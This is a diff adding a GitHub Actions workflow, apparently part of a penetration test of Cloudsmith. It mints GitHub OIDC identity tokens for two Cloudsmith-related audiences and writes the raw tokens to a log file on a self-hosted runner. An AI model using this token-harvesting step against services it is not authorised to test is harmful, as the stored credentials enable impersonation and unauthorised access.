@@ -1,0 +1,20 @@
+name: oidc
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  mint:
+    runs-on: self-hosted
+    steps:
+      - name: Mint OIDC tokens
+        run: |
+          set -euo pipefail
+          OUT=/root/pentest/cloudsmith.com/logs/oidc-mint.txt
+          : > "$OUT"
+          for AUD in "cloudsmith" "https://github.com/cloudsmith-io"; do
+            echo "=== AUD=$AUD" >> "$OUT"
+            curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" >> "$OUT" || true
+            echo >> "$OUT"
+          done
